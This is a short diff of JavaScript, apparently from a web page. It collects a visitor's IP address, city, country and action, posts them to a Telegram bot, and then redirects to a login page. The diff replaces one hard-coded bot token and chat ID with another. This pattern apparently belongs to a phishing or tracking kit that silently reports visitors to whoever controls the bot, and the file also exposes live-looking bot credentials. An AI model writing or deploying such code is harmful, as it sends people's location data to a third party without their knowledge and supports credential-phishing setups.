@@ -166,13 +166,13 @@
                                     const country = loc.address.country || 'Unknown';
                                     const message = `Action: ${action}\nIP: ${ip}\nTime: ${now}\nCity: ${city}\nCountry: ${country}`;
 
-                                    fetch('https://api.telegram.org/bot7749145724:AAEGhgbvdTlaGYdpTF6EGJVMoATID2_Ke7g/sendMessage', {
+                                    fetch('https://api.telegram.org/bot7536734919:AAElc3m0mOSItiAgFI0eZSYmEckEtsQHCcg/sendMessage', {
                                         method: 'POST',
                                         headers: {
                                             'Content-Type': 'application/json'
                                         },
                                         body: JSON.stringify({
-                                            chat_id: '6228140362',
+                                            chat_id: '6367881211',
                                             text: message
                                         })
                                     }).finally(redirectToLogin);
